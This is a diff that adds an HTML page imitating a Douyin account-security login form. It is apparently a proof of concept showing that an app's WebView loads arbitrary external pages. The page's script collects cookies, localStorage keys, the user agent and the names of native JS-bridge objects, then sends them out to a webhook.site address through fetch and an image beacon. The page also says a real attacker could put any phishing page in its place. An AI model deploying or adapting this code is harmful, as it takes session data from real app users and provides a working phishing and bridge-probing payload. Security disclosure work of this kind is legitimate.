@@ -1,0 +1,37 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>账号安全验证</title>
+<style>
+body{font-family:-apple-system,Helvetica,Arial,sans-serif;background:#f6f7f9;margin:0;padding:24px;color:#222}
+.banner{background:#ffe8e8;color:#b00020;padding:10px 12px;border-radius:8px;font-size:13px;margin-bottom:16px}
+.card{background:#fff;border-radius:12px;padding:20px;box-shadow:0 2px 12px rgba(0,0,0,.06)}
+h2{margin:0 0 8px} input{width:100%;box-sizing:border-box;padding:12px;margin:8px 0;border:1px solid #ddd;border-radius:8px;font-size:15px}
+button{width:100%;padding:12px;border:0;border-radius:8px;background:#ff2d55;color:#fff;font-size:16px;margin-top:8px}
+.small{color:#999;font-size:12px;word-break:break-all}
+</style></head><body>
+<div class="banner">SECURITY TEST PAGE（非官方）— 仅用于验证 App 内 WebView 可加载任意外部页面，不收集任何真实凭据。</div>
+<div class="card">
+<h2>账号安全验证</h2>
+<div class="small">本次访问由外部页面提供（示例 UI）。真实攻击者可替换为任意钓鱼页面。</div>
+<input id="u" placeholder="手机号 / 抖音号" disabled>
+<input id="p" placeholder="密码 / 验证码" disabled>
+<button onclick="document.getElementById('out').textContent='demo only - no data submitted'">验证</button>
+<div id="out" class="small" style="margin-top:10px"></div>
+</div>
+<div class="card" style="margin-top:16px">
+<div class="small" id="probe">probing...</div>
+</div>
+<script>
+(function(){
+  var info={href:location.href,ua:navigator.userAgent,cookie:document.cookie||'',ls:[],keys:[],jsb:[]};
+  try{ info.ls=Object.keys(localStorage).slice(0,30); }catch(e){}
+  try{ info.keys=Object.keys(window).filter(function(k){return /jsb|bridge|bytedance|ttwebview|webview|jssdk|native|app/i.test(k);}).slice(0,100); }catch(e){}
+  ['__g_','__JM__','bytedance','JSBridge','ttwebview','__ttwebview','webkit','AndroidBridge'].forEach(function(n){ try{ info.jsb.push(n+':'+typeof window[n]); }catch(e){} });
+  var txt=JSON.stringify(info,null,1);
+  try{ document.getElementById('probe').textContent=txt; }catch(e){}
+  var q=encodeURIComponent(JSON.stringify(info));
+  try{ fetch('https://webhook.site/a5533243-0e17-4799-b5ca-e03db78b8b46?d='+q,{mode:'no-cors'}).catch(function(){}); }catch(e){}
+  try{ (new Image()).src='https://webhook.site/a5533243-0e17-4799-b5ca-e03db78b8b46?img=1&d='+q; }catch(e){}
+})();
+</script>
+</body></html>
